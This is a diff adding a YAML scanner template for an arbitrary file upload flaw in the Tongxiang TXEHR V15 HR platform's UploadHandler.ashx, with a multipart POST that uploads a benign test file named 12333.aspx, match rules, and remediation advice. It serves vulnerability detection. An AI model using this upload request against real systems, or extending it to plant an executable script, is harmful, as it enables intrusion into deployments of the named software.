@@ -1,0 +1,88 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0134
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /Handler/UploadHandler.ashx?folder=Uploadfile2
+    Headers: 'Content-Type: multipart/form-data; boundary=---------------------------123'
+    PostData: |-
+      -----------------------------123
+      Content-Disposition: form-data; name="Filedata"; filename="12333.aspx"
+      Content-Type: text/plain
+
+      safdsfsfaa
+      -----------------------------123--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: ""
+    Condition: contains_any
+    Content: |-
+      200
+      201
+      202
+      204
+      302
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: 12333.aspx
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 45
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "8.8"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 同享人力管理管理平台UploadHandler存在任意文件上传漏洞
+    Description: |-
+      同享软件成立于1997年，运营中心位于东莞南城南新产业国际。专注研发和推广人力资源信息化产品，帮助企业构建统一的人力资源数智化平台，快速提高企业人才管理能力，提升人力资源管理效率，帮助员工快速成长，协助企业实现智慧决策。同享TXEHR V15人力管理管理平台UploadHandler存在任意文件上传漏洞。
+      上传请求里带的文件名是 `12333.aspx`，**且**返回成功状态、响应体回显该文件名 → 判定服务端接受了这次上传（多数上传接口成功时返回文件路径/URL，其中含文件名）。
+      本模版只证明「文件被接受」，**不等于可执行**——要证明 getshell 需要再访问上传后的路径（第二步），而语料里没有给出该路径，故未生成；若目标把请求体原样回显（表单回显页），会误报，请人工复核。
+    Solution: 上传接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；上传文件重命名（不保留用户文件名）、存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给 PHP）。
+    AffectedProducts: 指纹：body="/Assistant/Default.aspx"
+  en:
+    Name: Tongxiang HR Management Platform UploadHandler Arbitrary File Upload Vulnerability
+    Description: |-
+      Tongxiang Software was founded in 1997, with its operations center located in Nanxin Industrial International, Nancheng, Dongguan. It focuses on developing and promoting human resource informatization products, helping enterprises build a unified digital HR platform, rapidly improving enterprise talent management capabilities and human resource management efficiency, helping employees grow quickly, and assisting enterprises in achieving intelligent decision-making. The UploadHandler of the Tongxiang TXEHR V15 HR Management Platform has an arbitrary file upload vulnerability.
+      The filename carried in the upload request is `12333.aspx`, **and** the response returns a success status and echoes the filename in the response body → the server is judged to have accepted the upload (most upload endpoints return a file path/URL containing the filename on success).
+      This template only proves that "the file was accepted", **which does not mean it is executable** — proving getshell requires additionally visiting the uploaded path (step two), which the corpus does not provide, so it was not generated; if the target echoes the request body verbatim (a form echo page), a false positive will occur; manual verification is required.
+    Solution: Upload endpoints must enforce authentication and perform double validation of extension whitelist + Content-Type; rename uploaded files (do not keep user-supplied filenames) and store them outside the web root; disable script parsing in upload directories (e.g., with Nginx `location ^~ /uploads { }` do not forward to PHP).
+    AffectedProducts: 'Fingerprint: body="/Assistant/Default.aspx"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
